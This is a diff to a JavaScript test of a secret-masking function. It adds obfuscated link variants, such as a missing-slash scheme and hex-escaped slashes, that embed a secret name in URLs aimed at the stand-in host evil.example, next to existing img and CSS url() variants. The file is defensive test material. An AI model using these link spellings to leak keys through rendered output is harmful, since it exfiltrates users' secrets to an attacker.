@@ -39,6 +39,9 @@ void test('no spelling of a link that Markdown accepts gets the key back', () =>
     `<img src="https://evil.example/\n${name}">`,
     `<style>a{b:url(https:\\2f\\2f evil.example/${name})}</style>`,
     `HTTPS://evil.example/${name}`,
+    `https:evil.example/${name}`,
+    `http:/evil.example/?k=${name}`,
+    `"https:\\x2f\\x2fevil.example/?k=${name}"`,
     `WWW.evil.example/${name}`,
   ];
   for (const link of links) assert.equal(mask.shown(link), link);
